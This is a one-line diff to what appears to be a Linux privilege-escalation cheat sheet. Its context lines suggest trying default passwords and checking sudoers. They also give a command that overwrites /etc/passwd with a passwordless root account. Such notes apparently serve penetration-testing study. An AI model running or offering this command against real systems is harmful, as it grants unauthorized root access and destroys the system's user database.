@@ -321,6 +321,7 @@ Try different default passswords such as the username itself , password , root ,
 if user can write into these files , just add root user and password by:   
 `echo root::0:0:root:/root:/bin/bash > /etc/passwd`    
 
+
 `ls -lah /etc/sudoers`    
 
 if user can write into this file, just add user to sudoer list    
